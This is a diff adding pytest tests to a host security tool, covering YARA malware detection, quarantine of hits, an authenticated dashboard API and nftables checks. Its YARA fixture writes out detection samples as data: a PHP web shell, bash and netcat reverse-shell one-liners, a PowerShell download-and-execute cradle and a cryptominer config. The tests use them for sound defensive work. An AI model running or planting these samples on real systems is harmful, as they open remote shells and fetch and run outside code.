@@ -161,3 +161,117 @@ def test_cli_smoke(tmp_path):
     for args in (["audit", "--json"], ["firewall", "--tcp", "22", "443"], ["block", "list"], ["alerts"]):
         r = subprocess.run([sys.executable, "-m", "sentinel", *args], capture_output=True, text=True, env=env)
         assert r.returncode in (0, 1), (args, r.stderr)
+
+
+# ---------------- YARA ----------------
+EICAR = r"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+SAMPLES = {
+    "eicar.com": EICAR,
+    "shell.php": "<?php if(isset($_POST['c'])) { system($_POST['c']); } ?>",
+    "rev.sh": "#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.5/4444 0>&1\n",
+    "miner.json": '{"url": "stratum+tcp://pool.example:3333", "donate-level": 1, "algo": "randomx"}',
+    "drop.ps1": "IEX (New-Object Net.WebClient).DownloadString('http://x/a.ps1')",
+    "README.txt": "Ransom notes say 'decrypt' and 'bitcoin' but this is benign documentation.",
+    "clean.py": "print('hello world')\n",
+}
+
+
+@pytest.fixture
+def samples(tmp_path):
+    d = tmp_path / "samples"
+    d.mkdir()
+    for name, body in SAMPLES.items():
+        (d / name).write_text(body)
+    return d
+
+
+def test_yara_detects_samples_and_ignores_clean(samples):
+    pytest.importorskip("yara")
+    from sentinel.yarascan import YaraScanner
+    hits = {os.path.basename(m.target): m.rule for m in YaraScanner().scan_path(str(samples))}
+    assert hits == {"eicar.com": "EICAR_Test_File", "shell.php": "PHP_Webshell_Generic",
+                    "rev.sh": "Shell_Reverse_Shell_Script", "miner.json": "Coinminer_XMRig_Like",
+                    "drop.ps1": "PowerShell_Download_Cradle"}
+
+
+def test_yara_bad_rule_file_is_skipped(tmp_path, samples):
+    pytest.importorskip("yara")
+    from sentinel.yarascan import YaraScanner
+    (tmp_path / "broken.yar").write_text("rule broken { condition: nope( }")
+    (tmp_path / "mine.yar").write_text('rule Custom_Marker { meta: severity = "low" strings: $a = "hello world" condition: $a }')
+    hits = [m for m in YaraScanner([str(tmp_path)]).scan_path(str(samples)) if m.rule == "Custom_Marker"]
+    assert len(hits) == 1 and hits[0].severity == "low"
+
+
+def test_yara_monitor_only_rescans_changed_files(cfg, ctx, samples):
+    pytest.importorskip("yara")
+    from sentinel.monitors.yaramon import YaraMonitor
+    mon = YaraMonitor({**cfg["monitors"]["yara"], "paths": [str(samples)], "scan_processes": False}, ctx)
+    mon.setup()
+    first = list(mon.check())
+    assert len(first) == 5 and all(a.indicators.get("path") for a in first)
+    assert list(mon.check()) == []
+    (samples / "new.sh").write_text("nc -e /bin/sh 1.2.3.4 9001")
+    assert [a.details["description"] for a in mon.check()]
+
+
+def test_responder_quarantines_yara_hits(tmp_path, cfg, samples):
+    r = Responder({**cfg["response"], "enabled": True, "dry_run": False, "quarantine_malware": True,
+                   "quarantine_dir": str(tmp_path / "q")}, cfg["state_dir"])
+    target = samples / "shell.php"
+    r.handle(Alert("critical", "yara", "Malware signature: x", {"yara": True}, {"path": str(target)}))
+    assert not target.exists() and len(list((tmp_path / "q").glob("*.quarantine"))) == 1
+
+
+# ---------------- dashboard ----------------
+@pytest.fixture
+def dash(cfg):
+    import json as _json
+    import threading
+    import urllib.request
+    from http.server import ThreadingHTTPServer
+    from sentinel.dashboard import DashboardState, make_handler
+    with open(cfg["alerts"]["jsonl_path"], "w") as fh:
+        fh.write(_json.dumps(Alert("high", "ids", "Port scan detected", {}, {"ip": "198.51.100.9"}).to_dict()) + "\n")
+        fh.write("not json\n")
+    st = DashboardState(cfg)
+    srv = ThreadingHTTPServer(("127.0.0.1", 0), make_handler(st))
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    base = f"http://127.0.0.1:{srv.server_address[1]}"
+
+    def call(path, body=None, token=st.token):
+        req = urllib.request.Request(base + path, data=None if body is None else _json.dumps(body).encode(),
+                                     headers={"X-Sentinel-Token": token} if token else {})
+        try:
+            with urllib.request.urlopen(req) as r:
+                return r.status, r.headers, r.read()
+        except urllib.error.HTTPError as e:
+            return e.code, e.headers, e.read()
+    yield call
+    srv.shutdown()
+
+
+def test_dashboard_auth_and_api(dash):
+    import json as _json
+    code, headers, body = dash("/", token=None)
+    assert code == 200 and b"Sentinel" in body and "frame-ancestors 'none'" in headers["Content-Security-Policy"]
+    assert dash("/api/status", token=None)[0] == 401
+    assert dash("/api/status", token="wrong")[0] == 401
+    alerts = _json.loads(dash("/api/alerts")[2])
+    assert len(alerts) == 1 and alerts[0]["indicators"]["ip"] == "198.51.100.9"
+    assert _json.loads(dash("/api/block", {"ip": "127.0.0.1"})[2])["ok"] is False
+    assert _json.loads(dash("/api/block", {"ip": "203.0.113.4", "ttl": 60})[2]) == {"ok": True, "dry_run": True}
+    assert _json.loads(dash("/api/status")[2])["engine_running"] is False
+
+
+def test_dashboard_never_uses_innerhtml():
+    from sentinel.dashboard import INDEX
+    assert "innerHTML" not in INDEX.read_text()
+
+
+@pytest.mark.skipif(not __import__("shutil").which("nft") or os.geteuid() != 0, reason="needs nft + root")
+def test_nft_scripts_pass_nft_check():
+    from sentinel.response import NFT_SETUP_SCRIPT
+    for script in (NFT_SETUP_SCRIPT, generate_nftables([22, 443], [53])):
+        r = subprocess.run(["nft", "-c", "-f", "-"], input=script, capture_output=True, text=True)
+        assert r.returncode == 0, r.stderr
